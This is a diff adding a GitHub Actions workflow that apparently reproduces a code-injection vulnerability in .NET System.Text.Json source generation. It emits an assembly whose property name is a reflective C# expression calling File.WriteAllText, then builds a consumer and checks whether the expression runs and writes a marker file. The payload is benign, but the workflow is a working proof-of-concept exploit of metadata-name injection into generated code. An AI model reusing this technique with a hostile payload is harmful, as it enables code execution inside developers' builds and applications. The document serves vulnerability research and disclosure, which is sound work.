@@ -1,0 +1,140 @@
+name: v5-h068-r2 stj metadata probe (inert)
+run-name: v5-h068-r2 stj metadata-name probe (inert)
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-h068-r2-stj.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: synthetic metadata-name source-generation probe
+        shell: bash
+        run: |
+          set -euo pipefail
+          dotnet --version
+          rm -f /tmp/v5h068-r2-marker
+          mkdir -p probe && cd probe
+          mkdir -p make consumer libs
+          cat > make/MakeLib.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          EOF
+          cat > make/Program.cs <<'EOF'
+          using System;
+          using System.Reflection;
+          using System.Reflection.Emit;
+
+          internal static class Program
+          {
+              private const string Payload =
+                  "GetType().BaseType.Assembly.GetType(\"System.IO.File\")" +
+                  ".GetMethod(\"WriteAllText\", new[] { typeof(string), typeof(string) })" +
+                  ".Invoke(null, new object[] { \"/tmp/v5h068-r2-marker\", \"EXEC-AS-CONSUMER\" })" +
+                  ".GetHashCode()";
+
+              private static void Main(string[] args)
+              {
+                  string mode = args.Length > 0 ? args[0] : "evil";
+                  string assemblyName = args.Length > 1 ? args[1] : "EvilLib";
+                  string typeName = args.Length > 2 ? args[2] : "EvilLib.Evil";
+                  string output = args.Length > 3 ? args[3] : "EvilLib.dll";
+                  string propName = mode == "evil" ? Payload : "Value";
+                  var ab = new PersistedAssemblyBuilder(new AssemblyName(assemblyName), typeof(object).Assembly);
+                  var mb = ab.DefineDynamicModule(assemblyName);
+                  var tb = mb.DefineType(typeName, TypeAttributes.Public | TypeAttributes.Class);
+                  var ctor = tb.DefineConstructor(MethodAttributes.Public, CallingConventions.Standard, Type.EmptyTypes);
+                  var cil = ctor.GetILGenerator();
+                  cil.Emit(OpCodes.Ldarg_0);
+                  cil.Emit(OpCodes.Call, typeof(object).GetConstructor(Type.EmptyTypes)!);
+                  cil.Emit(OpCodes.Ret);
+                  var getter = tb.DefineMethod("get_Payload", MethodAttributes.Public | MethodAttributes.SpecialName | MethodAttributes.HideBySig, typeof(int), Type.EmptyTypes);
+                  var gil = getter.GetILGenerator();
+                  gil.Emit(OpCodes.Ldc_I4, 42);
+                  gil.Emit(OpCodes.Ret);
+                  var prop = tb.DefineProperty(propName, PropertyAttributes.None, typeof(int), null);
+                  prop.SetGetMethod(getter);
+                  tb.CreateType();
+                  ab.Save(output);
+                  Console.WriteLine("wrote " + output + " mode=" + mode + " propLength=" + propName.Length);
+              }
+          }
+          EOF
+          dotnet run --project make/MakeLib.csproj -- evil EvilLib EvilLib.Evil libs/EvilLib.dll
+          dotnet run --project make/MakeLib.csproj -- good GoodLib GoodLib.Good libs/GoodLib.dll
+          cat > consumer/Consumer.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <EmitCompilerGeneratedFiles>true</EmitCompilerGeneratedFiles>
+              <CompilerGeneratedFilesOutputPath>$(BaseIntermediateOutputPath)generated</CompilerGeneratedFilesOutputPath>
+            </PropertyGroup>
+            <ItemGroup>
+              <Reference Include="EvilLib"><HintPath>../libs/EvilLib.dll</HintPath></Reference>
+              <Reference Include="GoodLib"><HintPath>../libs/GoodLib.dll</HintPath></Reference>
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > consumer/Program.cs <<'EOF'
+          using System;
+          using System.IO;
+          using System.Text.Json;
+          using System.Text.Json.Serialization;
+
+          [JsonSerializable(typeof(EvilLib.Evil))]
+          public partial class EvilContext : JsonSerializerContext { }
+
+          [JsonSerializable(typeof(GoodLib.Good))]
+          public partial class GoodContext : JsonSerializerContext { }
+
+          public static class Program
+          {
+              public static void Main()
+              {
+                  string marker = "/tmp/v5h068-r2-marker";
+                  Console.WriteLine("BEFORE=" + File.Exists(marker));
+                  var good = new GoodLib.Good();
+                  Console.WriteLine("GOOD_JSON=" + JsonSerializer.Serialize(good, GoodContext.Default.Good));
+                  Console.WriteLine("AFTER_GOOD=" + File.Exists(marker));
+                  var evil = new EvilLib.Evil();
+                  Console.WriteLine("AFTER_CTOR=" + File.Exists(marker));
+                  Console.WriteLine("EVIL_JSON=" + JsonSerializer.Serialize(evil, EvilContext.Default.Evil));
+                  Console.WriteLine("AFTER_EVIL=" + File.Exists(marker));
+                  Console.WriteLine("MARKER_CONTENT=" + (File.Exists(marker) ? File.ReadAllText(marker) : "<none>"));
+              }
+          }
+          EOF
+          cd consumer
+          dotnet build -v minimal
+          echo '--- generated files ---'
+          find obj/generated -type f | sort || true
+          echo '--- payload occurrences in generated source ---'
+          grep -R -n "GetType().BaseType" obj/generated || true
+          echo '--- run consumer ---'
+          dotnet run --no-build
+          echo '--- result ---'
+          ls -l /tmp/v5h068-r2-marker 2>/dev/null || echo NO_MARKER
+          cat /tmp/v5h068-r2-marker 2>/dev/null || true
